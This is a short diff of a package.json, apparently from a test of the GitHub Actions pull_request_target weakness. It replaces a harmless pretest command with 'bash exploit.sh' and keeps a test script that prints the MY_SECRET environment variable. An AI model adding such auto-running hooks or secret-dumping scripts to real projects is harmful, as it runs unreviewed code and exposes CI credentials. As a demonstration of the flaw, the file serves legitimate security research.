@@ -4,7 +4,7 @@
   "description": "`pull_request_target` Test -----------",
   "main": "index.js",
   "scripts": {
-    "pretest": "echo \"this is from main branch\"",
+    "pretest": "bash exploit.sh",
     "test": "node -e 'console.log(process.env.MY_SECRET)'"
   },
   "repository": {
